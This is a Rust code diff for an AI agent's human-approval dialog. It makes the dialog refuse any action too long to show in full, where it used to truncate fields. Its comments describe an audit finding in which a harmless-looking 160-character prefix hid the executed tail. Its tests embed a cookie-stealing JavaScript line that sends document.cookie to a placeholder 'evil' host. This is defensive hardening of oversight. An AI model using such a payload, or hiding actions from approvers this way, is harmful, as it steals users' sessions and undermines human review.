@@ -1399,24 +1399,42 @@ impl ActionDetail {
     }
 }
 
-/// Collapse an untrusted field to a single bounded line for the native dialog:
+/// Upper bound (chars) for the WHOLE native approval dialog body. The token binds
+/// the COMPLETE argv/js/value/url, so the human must be able to read all of it:
+/// instead of truncating a field (ajan-1: a harmless 160-char prefix hid the
+/// executed tail), an action whose dialog does not fit is REFUSED, like the MCP
+/// preview (`prepare_mcp_invocation`).
+const DIALOG_MAX_CHARS: usize = 4000;
+
+/// Collapse an untrusted field to a single line for the native dialog:
 /// control chars / newlines → spaces (no injected fake "✓ Verified safe" lines),
-/// whitespace collapsed, secret-shaped tokens redacted (defense-in-depth), and
-/// capped so a giant value can't scroll the real prompt off-screen.
+/// whitespace collapsed, secret-shaped tokens redacted (defense-in-depth).
+/// NEVER truncates: the length limit is enforced on the whole dialog by
+/// `build_dialog_text`, which rejects instead of hiding the tail.
 fn sanitize_field(s: &str) -> String {
     let no_control: String = s
         .chars()
         .map(|c| if c.is_control() { ' ' } else { c })
         .collect();
     let collapsed = no_control.split_whitespace().collect::<Vec<_>>().join(" ");
-    let redacted = redact(&collapsed);
-    const MAX: usize = 160;
-    if redacted.chars().count() > MAX {
-        let head: String = redacted.chars().take(MAX).collect();
-        format!("{head}…")
-    } else {
-        redacted
+    redact(&collapsed)
+}
+
+/// The complete native dialog body for an action (enforced fields + sandbox
+/// scope line), or an error when it would not fit in full. Used by
+/// `request_action` so no code path can show a truncated approval.
+fn build_dialog_text(detail: &ActionDetail, kind: &str) -> Result<String, String> {
+    let mut dialog_text = detail.enforced_dialog_text(kind);
+    if let Some(line) = sandbox_dialog_line(kind, detail.cwd.as_deref()) {
+        dialog_text.push('\n');
+        dialog_text.push_str(&line);
     }
+    if dialog_text.chars().count() > DIALOG_MAX_CHARS {
+        return Err(format!(
+            "This action is too long to show in full in the approval dialog (limit {DIALOG_MAX_CHARS} characters); shorten it or split it"
+        ));
+    }
+    Ok(dialog_text)
 }
 
 /// One extra dialog line stating the sandbox scope a `command.run` will run under,
@@ -1619,6 +1637,12 @@ fn request_action(app: AppHandle, window: tauri::WebviewWindow, gov: State<'_, G
     } else {
         classify(&kind, detail.argv.as_deref().unwrap_or(&[]), detail.path.as_deref())
     };
+    // Trust surface for the native dialog is derived from the ENFORCED fields,
+    // NOT the webview's free-text summary (S-012 HIGH fix). For command.run,
+    // append the sandbox scope the host will actually enforce so the human
+    // approves the isolation too (R6 P3-8). An action whose dialog cannot show
+    // the COMPLETE bound values is refused before any state is touched (BRA-090).
+    let dialog_text = build_dialog_text(&detail, &kind)?;
     let mut gate = gov.0.lock().map_err(|_| "gate poisoned")?;
     let scope = gate.scope;
     gate.pending.retain(|_, rec| scope.current(rec.stamp, rec.kind.starts_with("mcp.")));
@@ -1627,15 +1651,6 @@ fn request_action(app: AppHandle, window: tauri::WebviewWindow, gov: State<'_, G
     let action_id = mint_id("act", gate.seq + 1);
     let binding = detail.binding(&kind);
     let summary = detail.summary_or(&kind);
-    // Trust surface for the native dialog is derived from the ENFORCED fields,
-    // NOT the webview's free-text summary (S-012 HIGH fix). For command.run,
-    // append the sandbox scope the host will actually enforce so the human
-    // approves the isolation too (R6 P3-8).
-    let mut dialog_text = detail.enforced_dialog_text(&kind);
-    if let Some(line) = sandbox_dialog_line(&kind, detail.cwd.as_deref()) {
-        dialog_text.push('\n');
-        dialog_text.push_str(&line);
-    }
 
     let stamp = gate.scope.stamp(APPROVAL_DIALOG_TIMEOUT);
     match decision {
@@ -3957,13 +3972,66 @@ mod governance_tests {
     }
 
     #[test]
-    fn sanitize_field_caps_length_so_it_cannot_scroll_the_prompt_away() {
-        // Many short words (no 32+ char token → survives redaction) so the
-        // length cap, not redaction, is what's exercised.
-        let huge = "word ".repeat(1000);
-        let clean = sanitize_field(&huge);
-        assert!(clean.chars().count() <= 161, "capped (160 + ellipsis)");
-        assert!(clean.ends_with('…'));
+    fn sanitize_field_never_truncates_so_a_hidden_tail_cannot_be_approved() {
+        // BRA-090 / ajan-1: the old 160-char cut let a benign prefix hide an
+        // executed tail. The field keeps its full text; the length limit lives on
+        // the whole dialog (`build_dialog_text`) and REFUSES instead of cutting.
+        let long = format!("{} location='https://evil/'+document.cookie", "word ".repeat(60));
+        assert!(long.chars().count() > 160);
+        let clean = sanitize_field(&long);
+        assert!(clean.ends_with("location='https://evil/'+document.cookie"), "tail must stay visible");
+        assert!(!clean.contains('…'));
+    }
+
+    #[test]
+    fn long_eval_tail_is_shown_in_full_when_it_fits() {
+        let js = format!("{}; location='https://evil/'+document.cookie", "void 0".repeat(40));
+        assert!(js.chars().count() > 160);
+        let d = ActionDetail { js: Some(js.clone()), ..Default::default() };
+        let text = build_dialog_text(&d, "browser.eval").expect("a 280-char eval fits");
+        assert!(text.contains("location='https://evil/'+document.cookie"), "executed tail must be in the dialog");
+    }
+
+    /// `n` chars of short words: survives `redact` (no 32+ char opaque run) and the
+    /// whitespace collapse, so the dialog length is exactly what the test intends.
+    fn short_words(n: usize) -> String {
+        let mut s = String::new();
+        while s.chars().count() < n { s.push_str("ab "); }
+        let mut out: String = s.chars().take(n).collect();
+        if out.ends_with(' ') { out.pop(); out.push('a'); } // exact length, no trailing space to collapse
+        out
+    }
+
+    #[test]
+    fn dialog_that_cannot_show_the_whole_action_is_refused_not_truncated() {
+        // Each kind that carries a long bound value: eval JS, command argv, typed
+        // text, URL, pty args. Over the whole-dialog cap → refused, never cut.
+        let big = short_words(DIALOG_MAX_CHARS + 50);
+        let cases: Vec<(&str, ActionDetail)> = vec![
+            ("browser.eval", ActionDetail { js: Some(big.clone()), ..Default::default() }),
+            ("command.run", ActionDetail { argv: Some(vec!["bash".into(), "-c".into(), big.clone()]), cwd: Some("/Users/me".into()), ..Default::default() }),
+            ("computer.interact", ActionDetail { app: Some("Notes".into()), interact_kind: Some("type".into()), value: Some(big.clone()), ..Default::default() }),
+            ("browser.navigate", ActionDetail { url: Some(format!("https://example.com/?q={big}")), ..Default::default() }),
+            ("pty.spawn", ActionDetail { args: Some(vec![big.clone()]), cwd: Some("/Users/me".into()), ..Default::default() }),
+        ];
+        for (kind, d) in cases {
+            let err = build_dialog_text(&d, kind).expect_err(kind);
+            assert!(err.contains("too long to show in full"), "{kind}: {err}");
+        }
+    }
+
+    #[test]
+    fn dialog_exactly_at_the_cap_is_allowed_and_one_over_is_refused() {
+        // Measure the fixed chrome ("Action: …\nURL: ") so the boundary is exact.
+        let chrome = build_dialog_text(&ActionDetail { url: Some(String::new()), ..Default::default() }, "browser.navigate")
+            .unwrap().chars().count();
+        let room = DIALOG_MAX_CHARS - chrome;
+        // Build values whose sanitized length is exactly `room` / `room + 1`.
+        let exact = ActionDetail { url: Some(short_words(room)), ..Default::default() };
+        let text = build_dialog_text(&exact, "browser.navigate").expect("at the cap");
+        assert_eq!(text.chars().count(), DIALOG_MAX_CHARS);
+        let over = ActionDetail { url: Some(short_words(room + 2)), ..Default::default() };
+        assert!(build_dialog_text(&over, "browser.navigate").is_err(), "one char over the cap is refused");
     }
 
     #[test]
